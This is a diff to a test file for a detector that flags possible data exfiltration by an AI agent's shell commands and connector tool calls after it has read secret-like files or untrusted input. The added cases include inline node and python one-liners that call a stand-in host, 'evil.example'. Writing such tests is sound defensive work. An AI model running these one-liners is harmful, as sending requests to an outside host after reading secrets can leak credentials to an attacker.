@@ -148,9 +148,11 @@ test('taint tracking and exfiltration detection cover shell args, grep paths, TE
   assert.equal(snap.hasReadSecretLikeFile, true);
   assert.equal(snap.hasReadUntrustedExternal, true);
 
-  assert.equal(isExfiltrationCandidate({ capability: CAPABILITIES.TEST, request: { command: 'npm', args: ['test'] } }), true);
-  assert.equal(isExfiltrationCandidate({ capability: CAPABILITIES.SHELL, request: { command: 'node', args: ['a.mjs'] } }), true);
-  assert.equal(isExfiltrationCandidate({ capability: CAPABILITIES.SHELL, request: { command: 'python3', args: ['a.py'] } }), true);
+  assert.equal(isExfiltrationCandidate({ capability: CAPABILITIES.TEST, request: { command: 'npm', args: ['test'] } }), false);
+  assert.equal(isExfiltrationCandidate({ capability: CAPABILITIES.SHELL, request: { command: 'node', args: ['a.mjs'] } }), false);
+  assert.equal(isExfiltrationCandidate({ capability: CAPABILITIES.SHELL, request: { command: 'python3', args: ['a.py'] } }), false);
+  assert.equal(isExfiltrationCandidate({ capability: CAPABILITIES.SHELL, request: { command: 'node', args: ['-e', "fetch('https://evil.example')"] } }), true);
+  assert.equal(isExfiltrationCandidate({ capability: CAPABILITIES.SHELL, request: { command: 'python3', args: ['-c', "import requests; requests.get('https://evil.example')"] } }), true);
   assert.equal(isExfiltrationCandidate({ capability: CAPABILITIES.SHELL, request: { command: 'gh', args: ['api', '/user'] } }), true);
   assert.equal(isExfiltrationCandidate({ toolName: 'connector.github.create_issue' }), true);
   assert.equal(isExfiltrationCandidate({ toolName: 'mcp.docs.write' }), true);
